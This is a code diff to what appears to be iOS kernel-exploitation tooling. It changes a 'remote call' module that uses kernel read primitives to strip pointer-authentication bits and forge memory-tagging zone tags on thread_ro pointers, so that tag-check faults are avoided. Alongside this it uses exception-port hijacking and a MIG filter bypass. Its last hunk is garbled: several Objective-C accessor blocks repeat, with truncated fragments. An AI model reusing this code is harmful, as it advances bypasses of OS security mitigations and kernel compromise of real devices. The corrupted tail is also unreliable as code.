@@ -70,6 +70,8 @@ extern kern_return_t mach_vm_deallocate(task_t task, mach_vm_address_t address, 
 #define BREAKPOINT_DISABLE 0
 
 static uint64_t rc_plain_kernel_ptr(uint64_t v);  // defined below (canonical projection)
+static uint64_t rc_canonical_from_raw44(uint64_t v);  // defined below (PAC'd stored ptr -> canonical VA)
+static uint64_t rc_tro_tagged_from_raw(uint64_t v);  // defined below (thread_ro tagged deref form)
 
 uint64_t g_RC_targetProcOverride = 0;
 uint64_t g_RC_gadgetPacia = 0;
@@ -3525,7 +3527,8 @@ static RcSyntheticThreadState rc_thread_owner_state(uint64_t thread, uint64_t ta
     krw_set_nonfatal(true);
     uint64_t tro = 0, owner = 0;
     if (early_kread_checked(thread + off_thread_t_tro, &tro, sizeof(tro))) {
-        kread_note_ro_object(tro);  // thread_ro: untagged RO partition
+        tro = rc_tro_tagged_from_raw(tro);
+        kread_note_ro_object(rc_canonical_from_raw44(tro));  // seed canonical page; deref tagged
         if (!is_kaddr_valid(tro)) {
             result = RC_SYNTH_GONE;
         } else {
@@ -4650,6 +4653,50 @@ static uint64_t rc_plain_kernel_ptr(uint64_t v) {
     return v;
 }
 
+// Canonical untagged form of a raw stored kernel pointer whose top
+// bits are PAC, not a zone tag (t_tro on 24A446: raw read
+// 0xf4dc7e10221c51e0 -> "dummy thread tro invalid"). VA47 kernel
+// window here is VM_MIN + 44-bit offsets, so the VA lives in the low
+// 44 bits; rc_plain_kernel_ptr's low-48 mask keeps PAC bits 55:52
+// and projects to 0xffff7e... (below VM_MIN, invalid). Discard
+// everything above bit43 and rebase at VM_MIN (0xfffffe0000000000).
+static uint64_t rc_canonical_from_raw44(uint64_t v) {
+    if (!v)
+        return 0;
+    if ((v & 0xffff000000000000ULL) == 0xffff000000000000ULL)
+        return v;
+    return (v & 0x00000fffffffffffULL) | 0xfffffe0000000000ULL;
+}
+
+// Tagged form for dereferencing thread_ro. Canonicalizing the
+// PAC-signed t_tro passes is_kaddr_valid, but the first deref
+// (tro+0x28 tro_task) faults the carrier tag-check: panic
+// 2026-12-29-071739 "Kernel tag check fault (expected tagged
+// address: 0xf5fffe10221b72a0)", FAR given canonical — the
+// thread_ro zone tag on 24A446 is 0x5, and the RO window is NOT
+// untagged-safe for this zone (the canonical-safe reads at
+// 0xfffffe15d40945f0 are exception actions, a different zone).
+// Stored tagged logical VAs keep their own tag; canonical stores
+// pass through; PAC-signed stores (bits55:48 != 0xff) get the
+// panic-confirmed zone tag. The canonical page is separately
+// seeded via kread_note_ro_object at the call sites for the gate.
+static uint64_t rc_tro_tagged_from_raw(uint64_t v) {
+    uint64_t canon = rc_canonical_from_raw44(v);
+    if (!canon)
+        return 0;
+    uint64_t topByte = v >> 56;
+    uint64_t tag;
+    if ((topByte & 0xf0ULL) == 0xf0ULL && topByte != 0xffULL &&
+        (v & 0x00ff000000000000ULL) == 0x00ff000000000000ULL) {
+        tag = topByte & 0xfULL;  // stored tagged VA: keep its zone tag
+    } else if (topByte != 0xffULL) {
+        tag = 0x5ULL;            // PAC-signed store: thread_ro zone tag (24A446)
+    } else {
+        return canon;            // already canonical
+    }
+    return (canon & ~0x0f00000000000000ULL) | (tag << 56);
+}
+
 static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
     if (!thread || !task || !is_kaddr_valid(thread)) return false;
     // Canonical untagged candidates must not be dereferenced by the
@@ -4657,8 +4704,8 @@ static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
     // (lara panic-full-2026-12-27-202149). Fall back to the raw entry
     // (prior walk behavior) instead of probing it here.
     if (((thread >> 56) & 0xffULL) == 0xffULL) return false;
-    uint64_t tro = kread64(thread + off_thread_t_tro);
-    kread_note_ro_object(tro);  // thread_ro: untagged RO partition
+    uint64_t tro = rc_tro_tagged_from_raw(kread64(thread + off_thread_t_tro));
+    kread_note_ro_object(rc_canonical_from_raw44(tro));  // seed canonical page; deref tagged
     if (!tro || !is_kaddr_valid(tro)) return false;
     uint64_t ttask = kread64(tro + off_thread_ro_tro_task);
     return ttask && rc_plain_kernel_ptr(ttask) == rc_plain_kernel_ptr(task);
@@ -5513,12 +5560,15 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     }
     RC_DEBUG("[%s:%d] dummyThreadAddr=%#llx\n",
              __FUNCTION__, __LINE__, dummyThreadAddr);
-    uint64_t dummyThreadTro = kread64(dummyThreadAddr + off_thread_t_tro);
-    if (is_kaddr_valid(dummyThreadTro))
-        kread_note_ro_object(dummyThreadTro);  // thread_ro: untagged RO partition
-    // NOTE: no early invalid return here -- the t_tro discriminator
-    // below must run even when the configured offset reads garbage
-    // (device log 2026-12-29: tro invalid, probe never reached).
+    // t_tro is stored PAC-signed on 24A446; canonicalize to the
+    // untagged RO form before validating/noting (see
+    // rc_canonical_from_raw44). The hard fail moves below the +/-8
+    // discriminator: a wrong configured offset must reach the probe,
+    // not bail here.
+    uint64_t dummyThreadTro = rc_tro_tagged_from_raw(kread64(dummyThreadAddr + off_thread_t_tro));
+    bool troOk = is_kaddr_valid(dummyThreadTro);
+    if (troOk)
+        kread_note_ro_object(rc_canonical_from_raw44(dummyThreadTro));  // seed canonical page; derefs use tagged form
     RC_DEBUG("[%s:%d] dummyThreadTro=%#llx\n",
              __FUNCTION__, __LINE__, dummyThreadTro);
     {   // t_tro discriminator: XNU main tally (machine@248+264, then
@@ -5534,14 +5584,13 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         static int troProbeLogs = 0;
         uint64_t wantTask = rc_plain_kernel_ptr(selfTask);
         uint32_t cur = off_thread_t_tro;
-        uint64_t curTroTask = is_kaddr_valid(dummyThreadTro)
-            ? rc_plain_kernel_ptr(kread64(dummyThreadTro + off_thread_ro_tro_task)) : 0;
-        if (curTroTask != wantTask) {
+        uint64_t curTroTask = troOk ? rc_plain_kernel_ptr(kread64(dummyThreadTro + off_thread_ro_tro_task)) : 0;
+        if (!troOk || curTroTask != wantTask) {
             const uint32_t cands[6] = {0x408, 0x410, 0x418, 0x420, 0x428, 0x430};
             for (int ci = 0; ci < 6; ci++) {
-                uint64_t tro = kread64(dummyThreadAddr + cands[ci]);
+                uint64_t tro = rc_tro_tagged_from_raw(kread64(dummyThreadAddr + cands[ci]));
                 if (!is_kaddr_valid(tro)) continue;
-                kread_note_ro_object(tro);
+                kread_note_ro_object(rc_canonical_from_raw44(tro));
                 uint64_t back = rc_plain_kernel_ptr(kread64(tro + off_thread_ro_tro_task));
                 if (troProbeLogs++ < 12) {
                     printf("[RC] t_tro probe off=0x%x tro=%#llx tro_task=%#llx want=%#llx match=%d\n",
@@ -5561,10 +5610,12 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             }
         }
     }
-    dummyThreadTro = kread64(dummyThreadAddr + off_thread_t_tro);
-    if (is_kaddr_valid(dummyThreadTro))
-        kread_note_ro_object(dummyThreadTro);
-    if (!is_kaddr_valid(dummyThreadTro)) {
+    // Refresh at the (possibly adopted) offset; hard-fail only now.
+    dummyThreadTro = rc_tro_tagged_from_raw(kread64(dummyThreadAddr + off_thread_t_tro));
+    troOk = is_kaddr_valid(dummyThreadTro);
+    if (troOk)
+        kread_note_ro_object(rc_canonical_from_raw44(dummyThreadTro));
+    if (!troOk) {
         printf("[%s:%d] dummy thread tro invalid %#llx\n",
                __FUNCTION__, __LINE__, dummyThreadTro);
         pthread_cancel(dummyThread);
@@ -6461,8 +6512,8 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         pthread_create_suspended_np(&dummyThread, NULL, (void *(*)(void *))dummyFunc, NULL);
         g_RC_dummyThreadMach = pthread_mach_thread_np(dummyThread);
         g_RC_dummyThreadAddr = task_get_ipc_port_kobject(selfTask, g_RC_dummyThreadMach);
-        g_RC_dummyThreadTro  = kread64(g_RC_dummyThreadAddr + off_thread_t_tro);
-        kread_note_ro_object(g_RC_dummyThreadTro);  // thread_ro: untagged RO partition
+        g_RC_dummyThreadTro  = rc_tro_tagged_from_raw(kread64(g_RC_dummyThreadAddr + off_thread_t_tro));
+        kread_note_ro_object(rc_canonical_from_raw44(g_RC_dummyThreadTro));
         sleep(1);
         if (!set_exception_port_on_thread(secondExceptionPort, g_RC_callThreadAddr, useMigFilterBypass)) {
             if(useMigFilterBypass)
@@ -6880,6 +6931,175 @@ int init_remote_call_original_thread_only_with_first_exception_timeout(const cha
 - (void)setValue16:(uint16_t)value
 {
     [self writeFrom:&value size:sizeof(value)];
+}
+
+- (uint16_t)value16
+{
+    uint16_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+- (void)setValue32:(uint32_t)value
+{
+    [self writeFrom:&value size:sizeof(value)];
+}
+
+- (uint32_t)value32
+{
+    uint32_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+- (void)setValue64:(uint64_t)value
+{
+    [self writeFrom:&value size:sizeof(value)];
+}
+
+- (uint64_t)value64
+{
+    uint64_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+@end
+
+void remote_call_with_session(RemoteCallSession *session, void (^block)(void))
+{
+    if (!block)
+        return;
+
+    if (!session) {
+        block();
+        return;
+    }
+
+    RemoteCallState *state = [session remoteCallStatePointer];
+    RemoteCallState *previous = remote_call_push_state(state);
+    @try {
+        block();
+    } @finally {
+        remote_call_pop_state(previous);
+    }
+}
+riteFrom:&value size:sizeof(value)];
+}
+
+- (uint16_t)value16
+{
+    uint16_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+- (void)setValue32:(uint32_t)value
+{
+    [self writeFrom:&value size:sizeof(value)];
+}
+
+- (uint32_t)value32
+{
+    uint32_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+- (void)setValue64:(uint64_t)value
+{
+    [self writeFrom:&value size:sizeof(value)];
+}
+
+- (uint64_t)value64
+{
+    uint64_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+@end
+
+void remote_call_with_session(RemoteCallSession *session, void (^block)(void))
+{
+    if (!block)
+        return;
+
+    if (!session) {
+        block();
+        return;
+    }
+
+    RemoteCallState *state = [session remoteCallStatePointer];
+    RemoteCallState *previous = remote_call_push_state(state);
+    @try {
+        block();
+    } @finally {
+        remote_call_pop_state(previous);
+    }
+}
+   uint8_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+- (void)setValue16:(uint16_t)value
+{
+    [self writeFrom:&value size:sizeof(value)];
+}
+
+- (uint16_t)value16
+{
+    uint16_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+- (void)setValue32:(uint32_t)value
+{
+    [self writeFrom:&value size:sizeof(value)];
+}
+
+- (uint32_t)value32
+{
+    uint32_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+- (void)setValue64:(uint64_t)value
+{
+    [self writeFrom:&value size:sizeof(value)];
+}
+
+- (uint64_t)value64
+{
+    uint64_t value = 0;
+    [self readTo:&value size:sizeof(value)];
+    return value;
+}
+
+@end
+
+void remote_call_with_session(RemoteCallSession *session, void (^block)(void))
+{
+    if (!block)
+        return;
+
+    if (!session) {
+        block();
+        return;
+    }
+
+    RemoteCallState *state = [session remoteCallStatePointer];
+    RemoteCallState *previous = remote_call_push_state(state);
+    @try {
+        block();
+    } @finally {
+        remote_call_pop_state(previous);
+    }
+}
+riteFrom:&value size:sizeof(value)];
 }
 
 - (uint16_t)value16
